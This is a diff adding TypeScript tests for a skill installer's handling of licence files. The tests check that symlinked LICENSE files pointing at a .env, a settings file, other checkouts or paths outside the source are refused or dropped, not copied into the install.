+    "a skill folder that is a link installs as that link: nothing is written into the source",
+    async () => {
+      const a = join(tempDir, "A");
+      const b = join(tempDir, "B");
+      await mkdir(join(a, ".git"), { recursive: true });
+      await mkdir(join(a, "vendor"), { recursive: true });
+      await writeFile(join(a, "LICENSE"), "A proprietary\n");
+      await mkdir(join(b, ".git"), { recursive: true });
+      await mkdir(join(b, "skills", "foo"), { recursive: true });
+      await writeFile(join(b, "LICENSE"), "B MIT\n");
+      await writeFile(
+        join(b, "skills", "foo", "SKILL.md"),
+        "---\nname: foo\nversion: 1.0.0\n---\n# Foo\n",
+      );
+      await symlink(join(b, "skills", "foo"), join(a, "vendor", "foo"));
+      const link = join(a, "vendor", "foo");
+      // Eval walks a/vendor/foo up to A's git root and credits A/LICENSE.
+      expect(await findInheritedLicenseFile(link)).toEqual({
+        path: join("..", "..", "LICENSE"),
+        source: "repository",
+      });
+      const result = await install(link, link, parseSource(link));
+      // The install is a link to B/skills/foo itself (fs.cp keeps a linked
+      // root): carrying would write into the user's source folder.
+      expect((await lstat(result.path)).isSymbolicLink()).toBe(true);
+      expect(result.licenseCarried).toBeUndefined();
+      // Named, from the lookup the preview shares (#1014).
+      const refused = {
+        file: "LICENSE",
+        from: "LICENSE",
+        reason: "linked-skill-folder",
+      };
+      expect(result.licenseNotCarried).toEqual(refused);
+      expect(await readSourceLicense(link)).toEqual({ refused });
+      // `fs.cp` follows `link/` and makes a real copy: that one is carried.
+      expect((await readSourceLicense(`${link}/`)).license?.file).toBe(
+        "LICENSE",
+      );
+      expect(await licenseFiles(join(b, "skills", "foo"))).toEqual([]);
+    },
+  );
+
+  test.skipIf(process.platform === "win32")(
+    "a skill named through a linked parent folder carries the licence asm eval credits on that path",
+    async () => {
+      const a = join(tempDir, "A");
+      const b = join(tempDir, "B");
+      await mkdir(join(a, ".git"), { recursive: true });
+      await writeFile(join(a, "LICENSE"), "A proprietary\n");
+      await mkdir(join(b, ".git"), { recursive: true });
+      await writeFile(join(b, "LICENSE"), "B MIT\n");
+      await writeSkill(join(b, "skills", "foo"));
+      await symlink(join(b, "skills"), join(a, "vendor"));
+      const skill = join(a, "vendor", "foo");
+      const result = await install(skill, skill, parseSource(skill));
+      expect((await lstat(result.path)).isSymbolicLink()).toBe(false);
+      expect(await readFile(join(result.path, "LICENSE"), "utf-8")).toBe(
+        "A proprietary\n",
+      );
+      expect(result.licenseCarried).toEqual({
+        file: "LICENSE",
+        from: "LICENSE",
+      });
+      expect(await licenseFiles(join(b, "skills", "foo"))).toEqual([]);
+    },
+  );
+
+  test.skipIf(process.platform === "win32")(
+    "a licence-named link to a file that is not a licence carries nothing",
+    async () => {
+      // A vendored collection inside the user's checkout links LICENSE to
+      // the checkout's .env; the skill's own link names a config file.
+      const outer = join(tempDir, "outer");
+      const coll = join(outer, "vendor", "coll");
+      const skill = join(coll, "skills", "foo");
+      await mkdir(join(outer, ".git"), { recursive: true });
+      await mkdir(skill, { recursive: true });
+      await writeFile(
+        join(outer, ".env"),
+        "OUTSIDE_MARKER=outside-content-1014\n",
+      );
+      await writeFile(join(outer, "settings.json"), "{}\n");
+      await writeFile(
+        join(skill, "SKILL.md"),
+        "---\nname: foo\nversion: 1.0.0\n---\n# Foo\n",
+      );
+      await symlink("../../.env", join(coll, "LICENSE"));
+      expect(await readSourceLicense(skill)).toEqual({
+        refused: {
+          file: "LICENSE",
+          from: ".env",
+          reason: "not-a-licence-file",
+        },
+      });
+      const viaCollection = await install(skill, skill, parseSource(skill));
+      expect(viaCollection.licenseCarried).toBeUndefined();
+      expect(viaCollection.licenseNotCarried).toMatchObject({
+        reason: "not-a-licence-file",
+      });
+      expect(await licenseFiles(viaCollection.path)).toEqual([]);
+
+      await rm(join(tempDir, "target"), { recursive: true, force: true });
+      await symlink("../../../../settings.json", join(skill, "LICENSE"));
+      const viaOwnLink = await install(skill, skill, parseSource(skill));
+      expect(viaOwnLink.licenseCarried).toBeUndefined();
+      expect(viaOwnLink.licenseNotCarried).toEqual({
+        file: "LICENSE",
+        from: "settings.json",
+        reason: "not-a-licence-file",
+      });
+    },
+  );
+
+  test.skipIf(process.platform === "win32")(
+    "a licence link to LICENSE-MIT.txt or LICENSES/<id>.txt is followed",
+    async () => {
+      const { root, skillDir } = await makeRepo({
+        "LICENSE-MIT.txt": "MIT text\n",
+      });
+      await symlink("LICENSE-MIT.txt", join(root, "LICENSE"));
+      const result = await install(root, skillDir);
+      expect(await readFile(join(result.path, "LICENSE"), "utf-8")).toBe(
+        "MIT text\n",
+      );
+      expect(result.licenseCarried).toEqual({
+        file: "LICENSE",
+        from: "LICENSE-MIT.txt",
+      });
+
+      await rm(join(tempDir, "target"), { recursive: true, force: true });
+      await rm(join(root, "LICENSE"));
+      await mkdir(join(root, "LICENSES"));
+      await writeFile(join(root, "LICENSES", "Apache-2.0.txt"), "Apache\n");
+      await symlink("../../LICENSES/Apache-2.0.txt", join(skillDir, "COPYING"));
+      const reuse = await install(root, skillDir);
+      expect(reuse.licenseCarried).toEqual({
+        file: "COPYING",
+        from: "LICENSES/Apache-2.0.txt",
+      });
+    },
+  );
+
+  test("the install writes the bytes the preview read, not a later file", async () => {
+    const { root, skillDir } = await makeRepo({ LICENSE: "changed later\n" });
+    const plan = {
+      source: githubSource(),
+      tempDir: root,
+      sourceDir: skillDir,
+      targetDir: join(tempDir, "target", "demo"),
+      skillName: "demo",
+      force: false,
+      providerName: "claude",
+      providerLabel: "Claude Code",
+      scope: "global" as const,
+      license: {
+        license: { file: "LICENSE", from: "LICENSE", bytes: ROOT_LICENSE },
+      },
+    };
+    const result = await executeInstall(plan);
+    expect(await readFile(join(result.path, "LICENSE"))).toEqual(ROOT_LICENSE);
+    // A preview that found nothing to carry: nothing is written.
+    const none = await executeInstall({
+      ...plan,
+      targetDir: join(tempDir, "target", "none"),
+      license: {},
+    });
+    expect(await licenseFiles(none.path)).toEqual([]);
+    expect(none.licenseCarried).toBeUndefined();
+  });
+
+  test("nothing above the install root is carried", async () => {
+    // A LICENSE beside the clone root is outside the source repository.
+    await writeFile(join(tempDir, "LICENSE"), "not the repo's\n");
+    const { root, skillDir } = await makeRepo();
+    const result = await install(root, skillDir);
+    expect(await licenseFiles(result.path)).toEqual([]);
+    expect(result.licenseCarried).toBeUndefined();
+  });
+
+  test("a local path inside a git checkout carries the checkout's root LICENSE", async () => {
+    const { root, skillDir } = await makeRepo({ LICENSE: ROOT_LICENSE });
+    await mkdir(join(root, ".git"));
+    // `asm install ./repo/skills/demo`: the scan root is the skill itself.
+    const result = await install(skillDir, skillDir, parseSource(skillDir));
+    expect(await readFile(join(result.path, "LICENSE"))).toEqual(ROOT_LICENSE);
+    expect(result.licenseCarried).toEqual({ file: "LICENSE", from: "LICENSE" });
+  });
+
+  test("a local path into an export without .git carries the root LICENSE, bounded as asm eval bounds it (#856)", async () => {
+    // A ZIP or `git archive` export: repo/LICENSE, repo/skills/demo, no .git.
+    const { root, skillDir } = await makeRepo({ LICENSE: ROOT_LICENSE });
+    await writeFile(join(tempDir, "LICENSE"), "beside the export\n");
+    expect(existsSync(join(root, ".git"))).toBe(false);
+    expect(await findInheritedLicenseFile(skillDir)).toEqual({
+      path: join("..", "..", "LICENSE"),
+      source: "collection",
+    });
+    const result = await install(skillDir, skillDir, parseSource(skillDir));
+    expect(await readFile(join(result.path, "LICENSE"))).toEqual(ROOT_LICENSE);
+    expect(result.licenseCarried).toEqual({ file: "LICENSE", from: "LICENSE" });
+  });
+
+  test("a git checkout below the given folder bounds the search, as asm eval bounds it", async () => {
+    // `asm install ./outer --all`: outer/repo is the checkout that holds
+    // the skill; outer's own LICENSE is above it and is not the skill's.
+    const outer = join(tempDir, "outer");
+    const { root } = await makeRepo();
+    await mkdir(join(root, ".git"));
+    await mkdir(outer);
+    await rename(root, join(outer, "repo"));
+    await writeFile(join(outer, "LICENSE"), "beside the checkout\n");
+    const movedSkill = join(outer, "repo", "skills", "demo");
+    const result = await install(outer, movedSkill, parseSource(outer));
+    expect(await licenseFiles(result.path)).toEqual([]);
+    expect(result.licenseCarried).toBeUndefined();
+  });
+
+  test("an export without .git bounds the search at the parent of its skills folder", async () => {
+    // Nothing in repo: the LICENSE beside it is above eval's bound.
+    const { skillDir } = await makeRepo({ "README.md": "# repo\n" });
+    await writeFile(join(tempDir, "LICENSE"), "beside the export\n");
+    const result = await install(skillDir, skillDir, parseSource(skillDir));
+    expect(await licenseFiles(result.path)).toEqual([]);
+    expect(result.licenseCarried).toBeUndefined();
+  });
+
+  test("a local path outside any git checkout and any skills folder carries nothing from above it", async () => {
+    const root = join(tempDir, "plain");
+    const skillDir = join(root, "demo");
+    await mkdir(skillDir, { recursive: true });
+    await writeFile(
+      join(skillDir, "SKILL.md"),
+      "---\nname: demo\nversion: 1.0.0\n---\n# Demo\n",
+    );
+    await writeFile(join(root, "LICENSE"), ROOT_LICENSE);
+    const result = await install(skillDir, skillDir, parseSource(skillDir));
+    expect(await licenseFiles(result.path)).toEqual([]);
+    expect(result.licenseCarried).toBeUndefined();
+    expect(existsSync(join(root, ".git"))).toBe(false);
+  });
+
+  test.skipIf(process.platform === "win32")(
+    "a skills link to an outside collection carries the named repo's LICENSE, never the collection's (direct and --all)",
+    async () => {
+      // repo/skills -> <home>/.claude/skills, with <home>/.claude/LICENSE.
+      const OUTSIDE_MARKER = "outside-content-1014-collection";
+      const home = join(tempDir, "home-like");
+      await writeSkill(join(home, ".claude", "skills", "q10"));
+      await writeFile(join(home, ".claude", "LICENSE"), OUTSIDE_MARKER);
+      const repo = join(tempDir, "repo");
+      await mkdir(join(repo, ".git"), { recursive: true });
+      await writeFile(join(repo, "LICENSE"), ROOT_LICENSE);
+      await symlink(join(home, ".claude", "skills"), join(repo, "skills"));
+      const skill = join(repo, "skills", "q10");
+      expect(await findInheritedLicenseFile(skill)).toEqual({
+        path: join("..", "..", "LICENSE"),
+        source: "repository",
+      });
+      for (const [i, root] of [skill, repo].entries()) {
+        const result = await executeInstall({
+          source: parseSource(root),
+          tempDir: root,
+          sourceDir: skill,
+          targetDir: join(tempDir, "target", `q10-${i}`),
+          skillName: "q10",
+          force: false,
+          providerName: "claude",
+          providerLabel: "Claude Code",
+          scope: "global",
+        });
+        expect(await readFile(join(result.path, "LICENSE"))).toEqual(
+          ROOT_LICENSE,
+        );
+        expect(result.licenseCarried).toEqual({
+          file: "LICENSE",
+          from: "LICENSE",
+        });
+      }
+    },
+  );
+
+  test.skipIf(process.platform === "win32")(
+    "a skills link into another git checkout carries nothing from that checkout (direct and --all)",
+    async () => {
+      const OUTSIDE_MARKER = "outside-content-1014-other-checkout";
+      const other = join(tempDir, "other");
+      await mkdir(join(other, ".git"), { recursive: true });
+      await writeFile(join(other, "LICENSE"), OUTSIDE_MARKER);
+      await writeSkill(join(other, "skills", "q9"));
+      const repo = join(tempDir, "repo");
+      await mkdir(join(repo, ".git"), { recursive: true });
+      await writeFile(join(repo, "LICENSE"), ROOT_LICENSE);
+      await symlink(join(other, "skills"), join(repo, "skills"));
+      const skill = join(repo, "skills", "q9");
+      for (const [i, root] of [skill, repo].entries()) {
+        const result = await executeInstall({
+          source: parseSource(root),
+          tempDir: root,
+          sourceDir: skill,
+          targetDir: join(tempDir, "target", `q9-${i}`),
+          skillName: "q9",
+          force: false,
+          providerName: "claude",
+          providerLabel: "Claude Code",
+          scope: "global",
+        });
+        expect(await readFile(join(result.path, "LICENSE"))).toEqual(
+          ROOT_LICENSE,
+        );
+        expect(result.licenseCarried).toEqual({
+          file: "LICENSE",
+          from: "LICENSE",
+        });
+      }
+    },
+  );
+
+  test("a plain folder with no .git and no skills folder carries nothing with --all, as by its direct path", async () => {
+    const root = join(tempDir, "plain");
+    const skill = join(root, "demo");
+    await writeSkill(skill);
+    await writeFile(join(root, "LICENSE"), ROOT_LICENSE);
+    expect(await findInheritedLicenseFile(skill)).toBeUndefined();
+    for (const given of [skill, root]) {
+      const result = await install(given, skill, parseSource(given));
+      expect(result.licenseCarried).toBeUndefined();
+      expect(result.licenseNotCarried).toBeUndefined();
+      expect(await licenseFiles(result.path)).toEqual([]);
+      await rm(join(tempDir, "target"), { recursive: true, force: true });
+    }
+  });
+
+  test.skipIf(process.platform === "win32" || process.getuid?.() === 0)(
+    "an ancestor that cannot be listed gives the result asm eval gives",
+    async () => {
+      // repo/skills/mid is 0111: eval's search for .git stops there, finds
+      // no skills folder below it, and credits nothing.
+      const repo = join(tempDir, "repo");
+      await mkdir(join(repo, ".git"), { recursive: true });
+      await writeFile(join(repo, "LICENSE"), ROOT_LICENSE);
+      const mid = join(repo, "skills", "mid");
+      const skill = join(mid, "u1");
+      await writeSkill(skill);
+      await chmod(mid, 0o111);
+      try {
+        expect(await findInheritedLicenseFile(skill)).toBeUndefined();
+        const result = await install(skill, skill, parseSource(skill));
+        expect(result.licenseCarried).toBeUndefined();
+        expect(result.licenseNotCarried).toBeUndefined();
+        expect(await licenseFiles(result.path)).toEqual([]);
+      } finally {
+        await chmod(mid, 0o755);
+      }
+    },
+  );
+
+  // Property: over every layout below, the install carries the file asm eval
+  // credits on the source path (byte-equal, under its name) or nothing; and
+  // nothing only for a refusal of the safe reader, named in the result.
+  test.skipIf(process.platform === "win32" || process.getuid?.() === 0)(
+    "over the licence corpus, the carried file is the one asm eval credits, or a named refusal",
+    async () => {
+      type Layout = {
+        name: string;
+        refusal?: "over-size-limit" | "not-a-licence-file";
+        build: (base: string) => Promise<{ root: string; skill: string }>;
+      };
+      const big = Buffer.alloc(MAX_FILE_SIZE + 1, "b");
+      const repoWith = async (
+        base: string,
+        files: Record<string, string | Buffer>,
+        git = true,
+      ) => {
+        const root = join(base, "repo");
+        const skill = join(root, "skills", "demo");
+        await writeSkill(skill);
+        if (git) await mkdir(join(root, ".git"), { recursive: true });
+        for (const [rel, content] of Object.entries(files)) {
+          await mkdir(dirname(join(root, rel)), { recursive: true });
+          await writeFile(join(root, rel), content);
+        }
+        return { root, skill };
+      };
+      const layouts: Layout[] = [
+        { name: "root LICENSE", build: (b) => repoWith(b, { LICENSE: "r\n" }) },
+        {
+          name: "export, root COPYING.md",
+          build: (b) => repoWith(b, { "COPYING.md": "c\n" }, false),
+        },
+        {
+          name: "nearer skills/LICENSE.md",
+          build: (b) =>
+            repoWith(b, { LICENSE: "r\n", "skills/LICENSE.md": "n\n" }),
+        },
+        {
+          name: "nearer LICENSE folder",
+          build: (b) =>
+            repoWith(b, { LICENSE: "r\n", "skills/LICENSE/x": "x\n" }),
+        },
+        {
+          name: "nearer link out of the repo",
+          build: async (b) => {
+            await writeFile(join(b, "outside.txt"), "outside-content-1014\n");
+            const r = await repoWith(b, { LICENSE: "r\n" });
+            await symlink(
+              join(b, "outside.txt"),
+              join(r.root, "skills", "LICENSE"),
+            );
+            return r;
+          },
+        },
+        {
+          name: "nearer dangling link",
+          build: async (b) => {
+            const r = await repoWith(b, { LICENSE: "r\n" });
+            await symlink("missing", join(r.root, "skills", "LICENSE"));
+            return r;
+          },
+        },
+        {
+          name: "nearer link loop",
+          build: async (b) => {
+            const r = await repoWith(b, { COPYING: "r\n" });
+            await symlink("LICENSE.txt", join(r.root, "skills", "LICENSE.md"));
+            await symlink("LICENSE.md", join(r.root, "skills", "LICENSE.txt"));
+            return r;
+          },
+        },
+        {
+          name: "nearer licence over the size limit",
+          refusal: "over-size-limit",
+          build: (b) => repoWith(b, { LICENSE: "r\n", "skills/LICENSE": big }),
+        },
+        {
+          name: "root licence over the size limit",
+          refusal: "over-size-limit",
+          build: (b) => repoWith(b, { LICENSE: big }),
+        },
+        {
+          name: "root licence of exactly MAX_FILE_SIZE",
+          build: (b) =>
+            repoWith(b, { LICENSE: Buffer.alloc(MAX_FILE_SIZE, "e") }),
+        },
+        {
+          name: "nearer link to a file that is not a licence",
+          refusal: "not-a-licence-file",
+          build: async (b) => {
+            const r = await repoWith(b, { LICENSE: "r\n", ".env": "x=1\n" });
+            await symlink("../.env", join(r.root, "skills", "LICENSE"));
+            return r;
+          },
+        },
+        {
+          name: "root link to LICENSE-MIT.txt",
+          build: async (b) => {
+            const r = await repoWith(b, { "LICENSE-MIT.txt": "m\n" });
+            await symlink("LICENSE-MIT.txt", join(r.root, "LICENSE"));
+            return r;
+          },
+        },
+        {
+          name: "export, LICENSE only beside it",
+          build: async (b) => {
+            await writeFile(join(b, "LICENSE"), "beside\n");
+            return repoWith(b, {}, false);
+          },
+        },
+        {
+          name: "plain folder, no skills folder",
+          build: async (b) => {
+            const root = join(b, "plain");
+            await writeSkill(join(root, "demo"));
+            await writeFile(join(root, "LICENSE"), "p\n");
+            return { root, skill: join(root, "demo") };
+          },
+        },
+        {
+          name: "checkout inside a folder with a LICENSE",
+          build: async (b) => {
+            await writeFile(join(b, "LICENSE"), "outer\n");
+            const r = await repoWith(b, {});
+            return { root: b, skill: r.skill };
+          },
+        },
+        {
+          name: "skills linked inside the repo",
+          build: async (b) => {
+            const root = join(b, "repo");
+            await mkdir(join(root, ".git"), { recursive: true });
+            await writeSkill(join(root, "pkgs", "demo"));
+            await writeFile(join(root, "LICENSE"), "r\n");
+            await writeFile(join(root, "pkgs", "LICENSE.md"), "pkgs\n");
+            await symlink("pkgs", join(root, "skills"));
+            return { root, skill: join(root, "skills", "demo") };
+          },
+        },
+        {
+          name: "skills linked to another checkout",
+          build: async (b) => {
+            const other = join(b, "other");
+            await mkdir(join(other, ".git"), { recursive: true });
+            await writeFile(join(other, "LICENSE"), "other\n");
+            await writeSkill(join(other, "skills", "demo"));
+            const root = join(b, "repo");
+            await mkdir(join(root, ".git"), { recursive: true });
+            await writeFile(join(root, "LICENSE"), "r\n");
+            await symlink(join(other, "skills"), join(root, "skills"));
+            return { root, skill: join(root, "skills", "demo") };
+          },
+        },
+        {
+          name: "repo named through a linked parent folder",
+          build: async (b) => {
+            const r = await repoWith(b, { LICENSE: "r\n" });
+            await symlink(r.root, join(b, "via"));
+            return {
+              root: join(b, "via"),
+              skill: join(b, "via", "skills", "demo"),
+            };
+          },
+        },
+        {
+          name: "unlistable ancestor",
+          build: async (b) => {
+            const r = await repoWith(b, { LICENSE: "r\n" });
+            const mid = join(r.root, "skills", "mid");
+            await writeSkill(join(mid, "demo"));
+            await chmod(mid, 0o111);
+            return { root: r.root, skill: join(mid, "demo") };
+          },
+        },
+      ];
+
+      let n = 0;
+      for (const layout of layouts) {
+        const base = join(tempDir, "corpus", String(n));
+        await mkdir(base, { recursive: true });
+        const { root, skill } = await layout.build(base);
+        const credited = await findInheritedLicenseFile(skill);
+        // By its direct path and with `--all` from the layout's root.
+        const sources = [
+          { given: skill, source: parseSource(skill) },
+          { given: root, source: parseSource(root) },
+        ];
+        for (const { given, source } of sources) {
+          const result = await executeInstall({
+            source,
+            tempDir: given,
+            sourceDir: skill,
+            targetDir: join(tempDir, "corpus-target", String(n++)),
+            skillName: "demo",
+            force: false,
+            providerName: "claude",
+            providerLabel: "Claude Code",
+            scope: "global",
+          });
+          const what = `${layout.name} (${given === skill ? "direct" : "--all"})`;
+          if (!credited) {
+            expect(result.licenseCarried, what).toBeUndefined();
+            expect(result.licenseNotCarried, what).toBeUndefined();
+            expect(await licenseFiles(result.path), what).toEqual([]);
+            continue;
+          }
+          const creditedPath = join(skill, credited.path);
+          if (layout.refusal) {
+            expect(result.licenseCarried, what).toBeUndefined();
+            expect(result.licenseNotCarried?.reason, what).toBe(layout.refusal);
+            expect(await licenseFiles(result.path), what).toEqual([]);
+            continue;
+          }
+          expect(result.licenseCarried?.file, what).toBe(
+            basename(creditedPath),
+          );
+          expect(
+            await readFile(join(result.path, basename(creditedPath))),
+            what,
+          ).toEqual(await readFile(creditedPath));
+        }
+        await chmod(join(base, "repo", "skills", "mid"), 0o755).catch(() => {});
+      }
+    },
+  );
+
+  test("a clone's licence search never leaves the clone", async () => {
+    // A clone without .git inside a checkout: eval's bound would be that
+    // checkout, which is not the source repository.
+    const outer = join(tempDir, "outer");
+    await mkdir(join(outer, ".git"), { recursive: true });
+    await writeFile(join(outer, "LICENSE"), "outside-content-1014-clone\n");
+    const clone = join(outer, "clone");
+    await writeSkill(join(clone, "demo"));
+    const result = await install(clone, join(clone, "demo"));
+    expect(result.licenseCarried).toBeUndefined();
+    expect(result.licenseNotCarried).toBeUndefined();
+    expect(await licenseFiles(result.path)).toEqual([]);
+  });
+
+  test("executeInstallAllProviders reports the carry from the primary install", async () => {
+    const { root, skillDir } = await makeRepo({ LICENSE: ROOT_LICENSE });
+    const result = await executeInstallAllProviders(
+      {
+        source: githubSource(),
+        tempDir: root,
+        sourceDir: skillDir,
+        targetDir: join(tempDir, "target", "demo"),
+        skillName: "demo",
+        force: false,
+        providerName: "agents",
+        providerLabel: "Agents",
+        scope: "global",
+      },
+      [],
+    );
+    expect(result.licenseCarried).toEqual({ file: "LICENSE", from: "LICENSE" });
+    expect(await readFile(join(result.path, "LICENSE"))).toEqual(ROOT_LICENSE);
+  });
+});
+
 // ─── executeInstallAllProviders scope tests ─────────────────────────────────
 
 describe("executeInstallAllProviders with project scope", () => {
@@ -4407,7 +5877,7 @@ describe.skipIf(process.platform === "win32")(
       await rm(tempDir, { recursive: true, force: true });
     });
 
-    test("keeps an internal relative link and the fs.cp rewrite of a link out of the folder", async () => {
+    test("keeps an internal relative link and drops a link out of the folder (#1019)", async () => {
       const sourceDir = join(tempDir, "source");
       const targetDir = join(tempDir, "target", "linked");
       await mkdir(join(sourceDir, "shared"), { recursive: true });
@@ -4440,9 +5910,12 @@ describe.skipIf(process.platform === "win32")(
       const link = join(targetDir, "skills", "s", "shared");
       expect(await readlink(link)).toBe("../../shared");
       await access(join(link, "notes.md"));
-      expect(await readlink(join(targetDir, "escape"))).toBe(
-        resolve(sourceDir, "../outside"),
-      );
+      await expect(lstat(join(targetDir, "escape"))).rejects.toMatchObject({
+        code: "ENOENT",
+      });
+      expect(result.linksDropped).toEqual([
+        { path: "escape", target: "../outside" },
+      ]);
     });
   },
 );
